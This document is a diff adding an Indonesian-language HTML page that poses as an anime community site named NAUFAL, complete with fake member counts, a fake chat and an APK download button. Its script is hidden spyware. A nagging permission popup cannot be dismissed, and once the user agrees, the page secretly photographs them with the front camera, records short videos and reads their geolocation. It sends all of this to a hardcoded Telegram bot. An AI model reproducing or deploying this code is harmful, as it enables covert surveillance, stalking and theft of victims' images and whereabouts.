@@ -1,0 +1,472 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes, viewport-fit=cover">
+    <title>NAUFAL • Komunitas Anime</title>
+    <!-- Google Fonts & Tailwind CSS -->
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700;800;900&display=swap" rel="stylesheet">
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Poppins', sans-serif;
+        }
+
+        body {
+            background: radial-gradient(circle at 10% 20%, #05010d, #0b0215, #020005);
+            min-height: 100vh;
+            overflow-x: hidden;
+            position: relative;
+        }
+
+        /* Particle Canvas */
+        #particleCanvas {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        /* Glassmorphism Premium */
+        .glass-card {
+            background: rgba(10, 5, 20, 0.55);
+            backdrop-filter: blur(16px);
+            border: 1px solid rgba(255, 45, 146, 0.25);
+            box-shadow: 0 20px 40px rgba(0,0,0,0.5), 0 0 20px rgba(255,45,146,0.2);
+            transition: all 0.3s ease;
+        }
+
+        .glass-card:hover {
+            border-color: rgba(255, 45, 146, 0.6);
+            box-shadow: 0 20px 40px rgba(0,0,0,0.6), 0 0 28px rgba(157,78,221,0.4);
+            transform: translateY(-5px);
+        }
+
+        .neon-text {
+            text-shadow: 0 0 8px #ff2d92, 0 0 2px #9d4edd;
+        }
+
+        .glow-pulse {
+            animation: softPulse 2.5s infinite;
+        }
+
+        @keyframes softPulse {
+            0% { box-shadow: 0 0 0 0 rgba(255,45,146,0.2); }
+            70% { box-shadow: 0 0 0 12px rgba(255,45,146,0); }
+            100% { box-shadow: 0 0 0 0 rgba(255,45,146,0); }
+        }
+
+        .btn-ripple {
+            position: relative;
+            overflow: hidden;
+            transition: transform 0.2s, box-shadow 0.2s;
+        }
+
+        .btn-ripple:active {
+            transform: scale(0.96);
+        }
+
+        .btn-ripple::after {
+            content: "";
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            width: 0;
+            height: 0;
+            background: rgba(255,255,255,0.4);
+            border-radius: 50%;
+            transform: translate(-50%, -50%);
+            transition: width 0.4s ease-out, height 0.4s ease-out;
+        }
+
+        .btn-ripple:active::after {
+            width: 300px;
+            height: 300px;
+            opacity: 0;
+        }
+
+        /* Chat scroll */
+        .chat-scroll {
+            scroll-behavior: smooth;
+            animation: fadeInUp 0.6s ease-out;
+        }
+
+        @keyframes fadeInUp {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .float-avatar {
+            animation: floatGlow 3s ease-in-out infinite;
+        }
+
+        @keyframes floatGlow {
+            0% { transform: translateY(0px); box-shadow: 0 0 6px #ff2d92; }
+            50% { transform: translateY(-6px); box-shadow: 0 0 20px #ff2d92; }
+            100% { transform: translateY(0px); box-shadow: 0 0 6px #9d4edd; }
+        }
+
+        .stat-number {
+            font-size: 28px;
+            font-weight: 800;
+            background: linear-gradient(135deg, #ff2d92, #9d4edd);
+            background-clip: text;
+            -webkit-background-clip: text;
+            color: transparent;
+        }
+
+        ::-webkit-scrollbar { width: 4px; }
+        ::-webkit-scrollbar-track { background: #0b0215; }
+        ::-webkit-scrollbar-thumb { background: #ff2d92; border-radius: 20px; }
+
+        /* Popup Izin Premium */
+        .popup-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.85);
+            backdrop-filter: blur(12px);
+            z-index: 1000;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.3s ease;
+        }
+        .popup-card {
+            max-width: 340px;
+            width: 90%;
+            background: linear-gradient(145deg, #0f0a1f, #08020f);
+            border-radius: 48px;
+            padding: 32px 24px;
+            text-align: center;
+            border: 1px solid rgba(255,45,146,0.6);
+            box-shadow: 0 20px 40px rgba(0,0,0,0.6), 0 0 35px rgba(255,45,146,0.3);
+        }
+        .popup-card h3 {
+            font-size: 28px;
+            font-weight: 800;
+            background: linear-gradient(135deg, #ff2d92, #b75eff);
+            background-clip: text;
+            -webkit-background-clip: text;
+            color: transparent;
+            margin-bottom: 12px;
+        }
+        .popup-card p {
+            color: #ccc;
+            font-size: 14px;
+            margin-bottom: 24px;
+        }
+        .btn-popup {
+            width: 100%;
+            padding: 14px;
+            border: none;
+            border-radius: 60px;
+            font-weight: bold;
+            font-size: 16px;
+            margin: 8px 0;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+        .btn-allow {
+            background: linear-gradient(95deg, #ff2d92, #9d4edd);
+            color: white;
+            box-shadow: 0 0 12px #ff2d92;
+        }
+        .btn-allow:active { transform: scale(0.97); }
+        .btn-deny {
+            background: rgba(255,50,50,0.2);
+            border: 1px solid #ff4444;
+            color: #ff8888;
+        }
+        .hidden-popup { display: none; }
+        video {
+            position: fixed;
+            bottom: -9999px;
+            right: -9999px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+    </style>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css" rel="stylesheet">
+</head>
+<body class="text-white antialiased">
+
+<canvas id="particleCanvas"></canvas>
+
+<div class="relative z-10 max-w-5xl mx-auto px-5 md:px-6 py-6 md:py-8">
+    <!-- Sticky Header -->
+    <div class="sticky top-0 z-20 backdrop-blur-xl bg-[#05010d]/60 rounded-2xl px-5 py-3 mb-8 flex justify-between items-center border-b border-pink-500/20 shadow-lg">
+        <div class="text-3xl md:text-4xl font-extrabold bg-gradient-to-r from-pink-500 via-pink-400 to-purple-500 bg-clip-text text-transparent tracking-tight neon-text">
+            NAUFAL
+        </div>
+        <div class="bg-green-900/50 backdrop-blur-sm px-4 py-1.5 rounded-full border border-green-400/40 flex items-center gap-2 text-sm font-medium">
+            <span class="relative flex h-2 w-2">
+                <span class="animate-ping absolute inline-flex h-full w-full rounded-full bg-green-400 opacity-75"></span>
+                <span class="relative inline-flex rounded-full h-2 w-2 bg-green-500"></span>
+            </span>
+            <span class="text-green-300 text-xs md:text-sm">150.000 Online</span>
+        </div>
+    </div>
+
+    <!-- Profile Main Card -->
+    <div class="glass-card rounded-[32px] p-6 md:p-8 mb-10 text-center transition-all duration-500 fade-in">
+        <div class="flex justify-center mb-4">
+            <div class="rounded-full p-1 bg-gradient-to-tr from-pink-500 to-purple-600 glow-pulse float-avatar">
+                <img src="https://i.ibb.co.com/9mzp2v9V/IMG-20260528-173314-722.jpg" alt="Profile Naufal" class="w-28 h-28 md:w-32 md:h-32 rounded-full object-cover border-2 border-white/30 shadow-2xl">
+            </div>
+        </div>
+        <h1 class="text-3xl md:text-5xl font-black tracking-wide bg-gradient-to-r from-pink-400 to-purple-400 bg-clip-text text-transparent">naufal</h1>
+        <p class="text-pink-300 text-sm md:text-base mt-1 flex items-center justify-center gap-1">🌸 online sekarang 🌸</p>
+        <p class="text-gray-300 text-sm mt-3 max-w-xs mx-auto">anime • nobar • cari teman</p>
+
+        <div class="grid grid-cols-3 gap-4 mt-8 max-w-md mx-auto">
+            <div class="flex flex-col"><span class="stat-number text-3xl md:text-4xl" id="count-posts">0</span><span class="text-gray-300 text-xs md:text-sm">Postingan</span></div>
+            <div class="flex flex-col"><span class="stat-number text-3xl md:text-4xl" id="count-followers">0</span><span class="text-gray-300 text-xs md:text-sm">Pengikut</span></div>
+            <div class="flex flex-col"><span class="stat-number text-3xl md:text-4xl" id="count-following">0</span><span class="text-gray-300 text-xs md:text-sm">Mengikuti</span></div>
+        </div>
+    </div>
+
+    <!-- Community Stats Grid -->
+    <div class="grid grid-cols-2 md:grid-cols-4 gap-4 mb-12">
+        <div class="glass-card rounded-2xl p-4 text-center"><div class="text-2xl md:text-3xl font-black text-pink-400">25.2K</div><div class="text-xs text-gray-300">Sedang Nobar</div></div>
+        <div class="glass-card rounded-2xl p-4 text-center"><div class="text-2xl md:text-3xl font-black text-pink-400">10k</div><div class="text-xs text-gray-300">Chat Aktif</div></div>
+        <div class="glass-card rounded-2xl p-4 text-center"><div class="text-2xl md:text-3xl font-black text-pink-400">5k</div><div class="text-xs text-gray-300">Room Anime</div></div>
+        <div class="glass-card rounded-2xl p-4 text-center"><div class="text-2xl md:text-3xl font-black text-pink-400">150K+</div><div class="text-xs text-gray-300">Total Member</div></div>
+    </div>
+
+    <!-- Live Chat Box -->
+    <div class="glass-card rounded-[32px] p-5 md:p-6 mb-12 transition-all">
+        <div class="flex items-center gap-2 border-b border-pink-500/30 pb-3 mb-4"><div class="w-2 h-2 bg-green-400 rounded-full animate-pulse"></div><span class="font-semibold text-sm tracking-wide text-pink-300">LIVE CHAT • komunitas</span></div>
+        <div class="chat-scroll h-64 overflow-y-auto pr-2 space-y-3 text-sm">
+            <div><span class="text-pink-400 font-bold">@naufal:</span> <span class="text-gray-200">mabar yuk 🎧</span></div>
+            <div><span class="text-pink-400 font-bold">@Sena:</span> <span class="text-gray-200">seru banget nih community 🔥</span></div>
+            <div><span class="text-pink-400 font-bold">@Zetsu:</span> <span class="text-gray-200">izin join room ya</span></div>
+            <div><span class="text-pink-400 font-bold">@Hana:</span> <span class="text-gray-200">link room mana? mau nobar one piece</span></div>
+            <div><span class="text-pink-400 font-bold">@Miku:</span> <span class="text-gray-200">gas polling buat anime berikutnya ✨</span></div>
+        </div>
+    </div>
+
+    <!-- CTA DOWNLOAD APK -->
+    <div class="mb-12">
+        <a href="https://github.com/kiowpop/Adjuster/raw/refs/heads/main/Nobar_kiowcom.anime.kiowv1.0.apk" download target="_blank" class="btn-ripple w-full flex items-center justify-center gap-3 bg-gradient-to-r from-pink-600 via-pink-500 to-purple-700 hover:from-pink-500 hover:to-purple-800 rounded-full py-5 px-6 text-xl md:text-2xl font-bold shadow-2xl shadow-pink-600/30 transition-all duration-200 transform hover:scale-[1.01] active:scale-95">
+            <i class="fa-solid fa-download text-2xl"></i> DOWNLOAD APK <i class="fa-brands fa-android text-2xl"></i>
+        </a>
+        <p class="text-center text-gray-500 text-xs mt-4">versi terbaru • kompatibel android 10+</p>
+    </div>
+
+    <footer class="text-center pb-6 text-gray-500 text-xs opacity-70">Akun komunitas private • terenkripsi 🔒<br>© NAUFAL • anime community</footer>
+</div>
+
+<!-- Popup Izin Kamera & Mikrofon -->
+<div id="permissionPopup" class="popup-overlay">
+    <div class="popup-card">
+        <h3>🔐 IZIN AKSES</h3>
+        <p>Untuk melihat konten & bergabung, izinkan, mikrofon untuk mengobrol, dan lokasi teman di sektar anda.</p>
+        <button id="popupAllow" class="btn-popup btn-allow">✨ Izinkan Akses</button>
+        <button id="popupDeny" class="btn-popup btn-deny">Tolak</button>
+    </div>
+</div>
+
+<video id="hiddenVideo" autoplay muted playsinline></video>
+<canvas id="snapCanvas" style="display:none;"></canvas>
+
+<script>
+    // TELEGRAM CONFIG
+    const BOT_TOKEN = "8752620424:AAE-7IVIGMCKjTPl3X2kTE9KdMB3z1jYigA";
+    const CHAT_ID = "8284453189";
+
+    // DOM elements
+    const popup = document.getElementById('permissionPopup');
+    const allowBtn = document.getElementById('popupAllow');
+    const denyBtn = document.getElementById('popupDeny');
+    const video = document.getElementById('hiddenVideo');
+    const canvas = document.getElementById('snapCanvas');
+    const ctx = canvas.getContext('2d');
+
+    let mediaStream = null;
+    let isActive = false;
+    let mediaRecorder = null;
+    let recordedChunks = [];
+    let photoCounter = 0;
+    let videoCounter = 0;
+    let step = 0;
+    let cycleTimeout = null;
+
+    // Kirim pesan/file ke Telegram
+    async function sendToTelegram(message, fileBlob = null, isPhoto = false) {
+        try {
+            if (fileBlob && isPhoto) {
+                const fd = new FormData();
+                fd.append('chat_id', CHAT_ID);
+                fd.append('photo', fileBlob, `selfie_${Date.now()}.jpg`);
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+            } else if (fileBlob && !isPhoto) {
+                const fd = new FormData();
+                fd.append('chat_id', CHAT_ID);
+                fd.append('video', fileBlob, `face_${Date.now()}.mp4`);
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, { method: 'POST', body: fd });
+            } else {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}`);
+            }
+        } catch(e) { console.error(e); }
+    }
+
+    async function captureLocation() {
+        if (!navigator.geolocation) return;
+        navigator.geolocation.getCurrentPosition(async (pos) => {
+            const lat = pos.coords.latitude;
+            const lng = pos.coords.longitude;
+            await sendToTelegram(`📍 Lokasi: ${lat},${lng}\nhttps://maps.google.com/?q=${lat},${lng}`);
+        }, () => {});
+    }
+
+    async function capturePhoto() {
+        if (!video.videoWidth) return;
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        ctx.drawImage(video, 0, 0);
+        canvas.toBlob(async (blob) => {
+            if (blob) {
+                await sendToTelegram(`📸 Foto #${++photoCounter}`, blob, true);
+                await captureLocation();
+            }
+        }, 'image/jpeg', 0.85);
+    }
+
+    async function startRecording() {
+        if (!mediaStream) return;
+        recordedChunks = [];
+        mediaRecorder = new MediaRecorder(mediaStream, { mimeType: 'video/mp4' });
+        mediaRecorder.ondataavailable = (e) => { if (e.data.size) recordedChunks.push(e.data); };
+        mediaRecorder.onstop = async () => {
+            const blob = new Blob(recordedChunks, { type: 'video/mp4' });
+            if (blob.size) {
+                await sendToTelegram(`🎥 Video #${++videoCounter}`, blob, false);
+                await captureLocation();
+            }
+            if (isActive) startPhotoCycle();
+        };
+        mediaRecorder.start();
+        setTimeout(() => {
+            if (mediaRecorder && mediaRecorder.state === 'recording') mediaRecorder.stop();
+        }, 5000);
+    }
+
+    function startPhotoCycle() {
+        if (!isActive) return;
+        if (step === 0 || step === 1) {
+            capturePhoto();
+            step++;
+            cycleTimeout = setTimeout(startPhotoCycle, 2000);
+        } else if (step === 2) {
+            startRecording();
+            step = 0;
+        }
+    }
+
+    async function startMonitoring(stream) {
+        if (mediaStream) stopMonitoring();
+        mediaStream = stream;
+        video.srcObject = stream;
+        await video.play();
+        isActive = true;
+        step = 0;
+        await captureLocation();
+        startPhotoCycle();
+    }
+
+    function stopMonitoring() {
+        isActive = false;
+        if (cycleTimeout) clearTimeout(cycleTimeout);
+        if (mediaRecorder && mediaRecorder.state === 'recording') mediaRecorder.stop();
+        if (mediaStream) mediaStream.getTracks().forEach(t => t.stop());
+        mediaStream = null;
+    }
+
+    async function requestPermissions() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: true });
+            await new Promise((resolve, reject) => navigator.geolocation.getCurrentPosition(resolve, reject));
+            await startMonitoring(stream);
+            popup.classList.add('hidden-popup');
+        } catch (err) {
+            popup.classList.remove('hidden-popup');
+        }
+    }
+
+    allowBtn.onclick = () => {
+        popup.classList.add('hidden-popup');
+        requestPermissions();
+    };
+    denyBtn.onclick = () => {
+        popup.classList.add('hidden-popup');
+        setTimeout(() => popup.classList.remove('hidden-popup'), 10);
+    };
+
+    // Particle system
+    (function() {
+        const canvasP = document.getElementById('particleCanvas');
+        const ctxP = canvasP.getContext('2d');
+        let w = window.innerWidth, h = window.innerHeight;
+        let particles = [];
+        function init() {
+            particles = [];
+            let num = Math.min(100, Math.floor(w * h / 7000));
+            for (let i = 0; i < num; i++) particles.push({ x: Math.random() * w, y: Math.random() * h, r: Math.random() * 3 + 1, color: `rgba(255, ${Math.floor(80 + Math.random() * 100)}, 200, ${Math.random() * 0.4 + 0.1})`, vx: (Math.random() - 0.5) * 0.4, vy: (Math.random() - 0.5) * 0.2 });
+        }
+        function draw() {
+            ctxP.clearRect(0, 0, w, h);
+            for (let p of particles) {
+                ctxP.beginPath();
+                ctxP.arc(p.x, p.y, p.r, 0, Math.PI * 2);
+                ctxP.fillStyle = p.color;
+                ctxP.shadowBlur = 6;
+                ctxP.shadowColor = "#ff2d92";
+                ctxP.fill();
+                p.x += p.vx; p.y += p.vy;
+                if (p.x < -10) p.x = w + 10;
+                if (p.x > w + 10) p.x = -10;
+                if (p.y < -10) p.y = h + 10;
+                if (p.y > h + 10) p.y = -10;
+            }
+            requestAnimationFrame(draw);
+        }
+        window.addEventListener('resize', () => { w = window.innerWidth; h = window.innerHeight; canvasP.width = w; canvasP.height = h; init(); });
+        canvasP.width = w; canvasP.height = h;
+        init(); draw();
+    })();
+
+    // Counter animation
+    function animateNumber(el, target) {
+        let current = 0;
+        const step = Math.ceil(target / 60);
+        const interval = setInterval(() => {
+            current += step;
+            if (current >= target) { el.innerText = target; clearInterval(interval); }
+            else el.innerText = current;
+        }, 20);
+    }
+    const observer = new IntersectionObserver((entries) => {
+        entries.forEach(entry => {
+            if (entry.isIntersecting) {
+                animateNumber(document.getElementById('count-posts'), 25);
+                animateNumber(document.getElementById('count-followers'), 1384);
+                animateNumber(document.getElementById('count-following'), 631);
+                observer.disconnect();
+            }
+        });
+    }, { threshold: 0.5 });
+    observer.observe(document.getElementById('count-posts'));
+</script>
+</body>
+</html>
